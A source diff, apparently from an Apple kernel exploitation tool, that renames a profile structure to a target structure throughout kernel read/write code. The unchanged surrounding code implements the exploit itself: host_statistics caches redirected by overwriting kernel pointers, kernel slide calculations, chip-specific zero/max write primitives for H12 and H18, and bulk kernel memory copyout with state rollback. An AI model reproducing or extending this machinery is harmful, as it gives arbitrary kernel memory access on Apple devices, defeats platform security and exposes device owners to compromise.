@@ -20,8 +20,8 @@ static const size_t kObservedWriteBufferLimit = 1U << 20;
 _Static_assert(HOST_VM_INFO64_COUNT == 0x68,
                "24B156 HOST_VM_INFO64 count changed");
 
-static BOOL BulkUsesComposedExactWrite(const KRWTargetProfile *profile) {
-    return profile && profile->transientZeroWrite;
+static BOOL BulkUsesComposedExactWrite(const KRWTarget *target) {
+    return target && target->transientZeroWrite;
 }
 
 static uint64_t BulkElapsedMilliseconds(uint64_t startTicks) {
@@ -149,31 +149,31 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     uint64_t originalEnd = 0;
     uint64_t ackOriginalEnd = 0;
     const size_t windowSize =
-        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadCount * sizeof(uint32_t);
     const size_t ackWindowSize =
-        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
-    if (_profile->bulkReadControlBase == 0 ||
-        _profile->bulkReadDataBase == 0 ||
-        _profile->bulkReadFlavor == 0 ||
-        _profile->bulkReadCount == 0 ||
-        _profile->bulkReadAckControlBase == 0 ||
-        _profile->bulkReadAckDataBase == 0 ||
-        _profile->bulkReadAckFlavor == 0 ||
-        _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
+        (size_t)_target.bulkReadAckCount * sizeof(uint32_t);
+    if (_target.bulkReadControlBase == 0 ||
+        _target.bulkReadDataBase == 0 ||
+        _target.bulkReadFlavor == 0 ||
+        _target.bulkReadCount == 0 ||
+        _target.bulkReadAckControlBase == 0 ||
+        _target.bulkReadAckDataBase == 0 ||
+        _target.bulkReadAckFlavor == 0 ||
+        _target.bulkReadAckCount == 0 ||
+        _target.bulkReadCount > HOST_VM_INFO64_COUNT ||
+        _target.bulkReadAckCount > HOST_VM_INFO64_COUNT ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kBulkPageSize ||
-        __builtin_add_overflow(_profile->bulkReadControlBase,
+        __builtin_add_overflow(_target.bulkReadControlBase,
                                self.slide, &control) ||
-        __builtin_add_overflow(_profile->bulkReadDataBase,
+        __builtin_add_overflow(_target.bulkReadDataBase,
                                self.slide, &originalData) ||
-        __builtin_add_overflow(_profile->bulkReadAckControlBase,
+        __builtin_add_overflow(_target.bulkReadAckControlBase,
                                self.slide, &ackControl) ||
-        __builtin_add_overflow(_profile->bulkReadAckDataBase,
+        __builtin_add_overflow(_target.bulkReadAckDataBase,
                                self.slide, &ackOriginalData) ||
         __builtin_add_overflow(control, 0x18ULL, &primaryPointerField) ||
-        __builtin_add_overflow(self.runtimeKernelBase, _profile->imageSize,
+        __builtin_add_overflow(self.runtimeKernelBase, _target.imageSize,
                                &imageEnd) ||
         __builtin_add_overflow(originalData, windowSize, &originalEnd) ||
         __builtin_add_overflow(ackOriginalData, ackWindowSize,
@@ -192,7 +192,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     kern_return_t hostReturn = KERN_FAILURE;
     mach_msg_type_number_t hostCount = 0;
     NSData *prime = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount,
+        _target.bulkReadFlavor, _target.bulkReadCount,
         kBulkPrimeCalls, &hostReturn, &hostCount);
     if (!prime || prime.length != windowSize) {
         return [self fail:[NSString stringWithFormat:
@@ -200,7 +200,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
             hostReturn, hostCount] code:84 error:error];
     }
     NSData *ackPrime = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount,
+        _target.bulkReadAckFlavor, _target.bulkReadAckCount,
         kBulkPrimeCalls, &hostReturn, &hostCount);
     if (!ackPrime || ackPrime.length != ackWindowSize) {
         return [self fail:[NSString stringWithFormat:
@@ -235,7 +235,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         [self write64MaxAtAddress:ackControl + 8 value:0x100
                             error:&ackError];
     NSData *ackFrozen = freezeAckCurrent ? BulkHostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
+        _target.bulkReadAckFlavor, _target.bulkReadAckCount, 1,
         &hostReturn, &hostCount) : nil;
     if (!ackFrozen || ackFrozen.length != ackWindowSize) {
         NSError *cleanupError = nil;
@@ -254,7 +254,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     KRWModelLoadResult *ackZeroResult = nil;
     KRWModelLoadResult *ackMaxResult = nil;
     BOOL redirected = NO;
-    if (BulkUsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
+    if (BulkUsesComposedExactWrite(&_target) && _target.zeroMapCount == 1) {
         // H12's carrier returns only after both stores are visible, so its
         // successful zero load can be released as soon as the cache confirms
         // the final pointer.
@@ -279,10 +279,10 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         if (redirected && observedPointer != originalData) {
             // A previously interrupted session (or a different kernel state)
             // can leave the primary cache pointed somewhere other than the
-            // profile's data base.  Adopt the observed pointer as this
+            // target's data base.  Adopt the observed pointer as this
             // session's baseline: every read retargets it before a copyout
             // and teardown restores this observed value, so nothing depends
-            // on the profile value matching the live kernel state.
+            // on the target value matching the live kernel state.
             uint64_t observedEnd = 0;
             BOOL adoptable =
                 KRWIsCanonicalKernelAddress(observedPointer) &&
@@ -345,7 +345,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:84 error:error];
     }
     NSData *frozen = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
+        _target.bulkReadFlavor, _target.bulkReadCount, 1,
         &hostReturn, &hostCount);
     if (!frozen || frozen.length != windowSize) {
         NSError *cleanupError = nil;
@@ -371,8 +371,8 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
 - (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t *)value
                                   error:(NSError **)error {
     if (!_bulk.active || _bulk.ackControl == 0 ||
-        _profile->bulkReadAckFlavor == 0 ||
-        _profile->bulkReadAckCount == 0) {
+        _target.bulkReadAckFlavor == 0 ||
+        _target.bulkReadAckCount == 0) {
         return [self fail:@"bulk acknowledgement requested without a cache"
                          code:85 error:error];
     }
@@ -383,7 +383,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     kern_return_t hostReturn = KERN_FAILURE;
     mach_msg_type_number_t hostCount = 0;
     NSData *snapshot = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
+        _target.bulkReadAckFlavor, _target.bulkReadAckCount, 1,
         &hostReturn, &hostCount);
     ++_bulk.pointerPollCount;
     if (!snapshot || snapshot.length < sizeof(uint64_t)) {
@@ -449,7 +449,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         issued = [self write64MaxAtAddress:_bulk.control + 0x18
                                      value:value loadResult:&maxResult
                                      error:error];
-    } else if (BulkUsesComposedExactWrite(_profile)) {
+    } else if (BulkUsesComposedExactWrite(&_target)) {
         // The acknowledgement cache treats the pointer field as data, so it
         // safely observes the zero+max pair without dereferencing the zero.
         issued = [self composedWrite64AtAddress:_bulk.control + 0x18
@@ -504,7 +504,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     size_t remaining = size;
     const uint64_t pageMask = kBulkPageSize - 1;
     const size_t windowSize =
-        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadCount * sizeof(uint32_t);
     while (remaining != 0) {
         if (_bulk.windowCount >= kBulkWindowLimit) {
             return [self fail:@"bulk session window limit reached"
@@ -530,10 +530,10 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = BulkHostStatisticsFill(
-            _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
+            _target.bulkReadFlavor, _target.bulkReadCount, 1,
             words, &hostCount);
         if (hostReturn != KERN_SUCCESS ||
-            hostCount != _profile->bulkReadCount) {
+            hostCount != _target.bulkReadCount) {
             return [self fail:[NSString stringWithFormat:
                 @"bulk copyout %@ failed kr=0x%x count=%u",
                 KRWHex64(windowStart), hostReturn, hostCount]
@@ -558,7 +558,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:87 error:error];
     }
     const size_t windowSize =
-        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadCount * sizeof(uint32_t);
     uint64_t addressEnd = 0;
     uint64_t windowEnd = 0;
     if (__builtin_add_overflow(address, sizeof(uint64_t), &addressEnd) ||
@@ -579,11 +579,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = BulkHostStatisticsFill(
-            _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
+            _target.bulkReadFlavor, _target.bulkReadCount, 1,
             words, &hostCount);
         ++_bulk.valuePollCount;
         if (hostReturn != KERN_SUCCESS ||
-            hostCount != _profile->bulkReadCount) {
+            hostCount != _target.bulkReadCount) {
             return [self fail:[NSString stringWithFormat:
                 @"observed write copy failed kr=0x%x count=%u",
                 hostReturn, hostCount] code:87 error:error];
@@ -614,9 +614,9 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     }
 
     const size_t primaryWindow =
-        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadCount * sizeof(uint32_t);
     const size_t ackWindow =
-        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadAckCount * sizeof(uint32_t);
     const struct {
         uint64_t start;
         size_t size;
@@ -650,8 +650,8 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     KRWModelLoadResult *zeroResult = nil;
     KRWModelLoadResult *maxResult = nil;
     BOOL issued = NO;
-    const BOOL h12DirectZero = _profile->hwxCPUSubtype == 3 &&
-        _profile->zeroMapCount == 1 && value == 0;
+    const BOOL h12DirectZero = _target.hwxCPUSubtype == 3 &&
+        _target.zeroMapCount == 1 && value == 0;
     if (h12DirectZero) {
         // H12's native zero carrier can publish parser residue after the
         // zero store. Its sealed direct writer has a dedicated exact-zero
@@ -661,7 +661,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     } else if (value == UINT64_MAX) {
         issued = [self write64MaxAtAddress:address value:value
                                  loadResult:&maxResult error:&writeError];
-    } else if (BulkUsesComposedExactWrite(_profile)) {
+    } else if (BulkUsesComposedExactWrite(&_target)) {
         issued = [self composedWrite64AtAddress:address value:value
                                   zeroLoadResult:&zeroResult
                                    maxLoadResult:&maxResult
@@ -685,8 +685,8 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     KRWModelLoadResult *rollbackZero = nil;
     KRWModelLoadResult *rollbackMax = nil;
     BOOL rollbackIssued = NO;
-    const BOOL h12RollbackZero = _profile->hwxCPUSubtype == 3 &&
-        _profile->zeroMapCount == 1 && baseline == 0;
+    const BOOL h12RollbackZero = _target.hwxCPUSubtype == 3 &&
+        _target.zeroMapCount == 1 && baseline == 0;
     if (h12RollbackZero) {
         rollbackIssued = [self write64ExactAtAddress:address value:baseline
                                           error:&rollbackError];
@@ -694,7 +694,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         rollbackIssued = [self write64MaxAtAddress:address value:baseline
                                          loadResult:&rollbackMax
                                               error:&rollbackError];
-    } else if (BulkUsesComposedExactWrite(_profile)) {
+    } else if (BulkUsesComposedExactWrite(&_target)) {
         rollbackIssued = [self composedWrite64AtAddress:address
                                                    value:baseline
                                           zeroLoadResult:&rollbackZero
@@ -857,7 +857,7 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         // read falls back to the sealed path instead of failing forever.
         NSError *directError = nil;
         BOOL directRestore = NO;
-        if (BulkUsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
+        if (BulkUsesComposedExactWrite(&_target) && _target.zeroMapCount == 1) {
             directRestore = [self composedWrite64AtAddress:
                 _bulk.control + 0x18
                                                    value:_bulk.originalData
@@ -921,13 +921,13 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                                                 value:_bulk.ackOriginalData
                                            loadResult:&ackRestoreMax
                                                 error:&restoreError];
-            if (ackRestored && _profile->zeroMapCount == 2) {
+            if (ackRestored && _target.zeroMapCount == 2) {
                 // This cache cannot acknowledge its own pointer. Only H18's
                 // asynchronous carrier needs the measured visibility bound.
                 usleep(1200 * 1000);
             }
-        } else if (BulkUsesComposedExactWrite(_profile) &&
-                   _profile->zeroMapCount == 1) {
+        } else if (BulkUsesComposedExactWrite(&_target) &&
+                   _target.zeroMapCount == 1) {
             ackRestored = [self composedWrite64AtAddress:
                 _bulk.ackControl + 0x18
                                                    value:_bulk.ackOriginalData
@@ -973,11 +973,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:86 error:error];
     }
     NSData *ackRearmed = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
+        _target.bulkReadAckFlavor, _target.bulkReadAckCount, 1,
         &hostReturn, &hostCount);
     if (!ackRearmed ||
         ackRearmed.length !=
-            (size_t)_profile->bulkReadAckCount * sizeof(uint32_t)) {
+            (size_t)_target.bulkReadAckCount * sizeof(uint32_t)) {
         return [self fail:[NSString stringWithFormat:
             @"bulk acknowledgement-cache refresh failed kr=0x%x count=%u",
             hostReturn, hostCount] code:86 error:error];
@@ -1003,10 +1003,10 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                          code:86 error:error];
     }
     NSData *rearmed = BulkHostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
+        _target.bulkReadFlavor, _target.bulkReadCount, 1,
         &hostReturn, &hostCount);
     size_t windowSize =
-        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
+        (size_t)_target.bulkReadCount * sizeof(uint32_t);
     if (!rearmed || rearmed.length != windowSize) {
         return [self fail:[NSString stringWithFormat:
             @"bulk primary-cache refresh failed kr=0x%x count=%u",
